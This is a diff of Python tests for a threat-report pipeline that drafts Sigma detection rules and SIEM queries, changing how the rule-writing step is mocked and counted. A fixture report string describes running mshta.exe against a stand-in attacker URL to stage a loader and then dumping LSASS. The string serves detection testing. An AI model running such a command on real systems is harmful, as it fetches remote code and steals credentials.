@@ -5,10 +5,10 @@ from pydantic_ai.models.test import TestModel
 
 from conftest import CORPUS, FakeGraph
 
-from modules import ai_engine
 from modules.database import TokenUsageRepository
 from modules.llm import Engine, Ledger
 from modules.pipeline import analysis as pipeline
+from modules.rule_writer import WrittenRules
 
 REPORT = (
     "The actor ran mshta.exe http://evil.example/a.hta to stage a loader, then dumped LSASS "
@@ -42,7 +42,7 @@ def fake_models(monkeypatch):
     monkeypatch.setattr(pipeline, "summarize_threat_report", lambda text, engine: "Summary.")
     monkeypatch.setattr(pipeline, "build_graph", lambda doc, engine, url: FakeGraph(analysis))
     monkeypatch.setattr(pipeline, "digest", lambda graph: "digest")
-    monkeypatch.setattr(pipeline, "draft_sigma_rules", lambda text, ocr, engine: AI_SIGMA)
+    monkeypatch.setattr(pipeline, "write_rules", lambda graph, doc, engine, url: WrittenRules(AI_SIGMA, [{"ok": True}]))
     monkeypatch.setattr(pipeline, "translate_to_siem", lambda drafts, engine: {"splunk": {"query": "index=*"}})
     monkeypatch.setattr(pipeline, "hunting_queries", lambda summary, ttps, iocs, engine: {"queries": []})
     monkeypatch.setattr(pipeline, "atomic_tests", lambda drafts, context, engine: [{"name": "t"}])
@@ -74,23 +74,19 @@ def test_full_run(fake_models, corpus):
 
 def test_full_run_through_the_model_layer(corpus, monkeypatch):
     """Every step calls the (test) model, gets typed output, and is counted once."""
-    real_draft = ai_engine.draft_sigma_rules
-
-    def draft(text, ocr, engine):
-        real_draft(text, ocr, engine)  # the call is made and counted; its filler text is too short to translate
-        return AI_SIGMA
-
-    monkeypatch.setattr(pipeline, "draft_sigma_rules", draft)
+    # The test model's filler steps have no quote in the report, so no rule could be written from them;
+    # the rule writer is covered in test_rules.py.
+    monkeypatch.setattr(pipeline, "write_rules", lambda graph, doc, engine, url: WrittenRules(AI_SIGMA, []))
     engine = _engine()
     events = list(pipeline.execute(_text_source(), engine, CORPUS))
     result = events[-1]["data"]
     assert events[-1]["stage"] == "complete", events[-1]
     assert result["errors"] == {}
     steps = sorted(c["step"] for c in result["usage"]["by_step"])
-    assert steps == ["atomic_tests", "attack_graph", "hunting", "siem", "sigma", "summary"]
+    assert steps == ["atomic_tests", "attack_graph", "hunting", "siem", "summary"]
 
     stored = [r for r in _usage_rows() if r["run_id"] == engine.ledger.run_id]
-    assert len(stored) == 6 and all(r["status"] == "ok" for r in stored)
+    assert len(stored) == 5 and all(r["status"] == "ok" for r in stored)
 
 
 def test_failed_step_is_reported_not_fatal(corpus, monkeypatch):
@@ -129,10 +125,6 @@ def test_short_pdf_is_rejected(monkeypatch):
     events = list(pipeline.execute(pipeline.acquire_pdf(b"%PDF", "x.pdf"), _engine(), "unused"))
     assert events[-1]["stage"] == "error"
     assert "from PDF (4 chars)" in events[-1]["message"]
-
-
-def test_sigma_drafts_lose_code_fences():
-    assert ai_engine._strip_fences("```yaml\ntitle: A\nfoo: 1\n---\n```") == "title: A\nfoo: 1"
 
 
 def test_all_routes_registered(client):
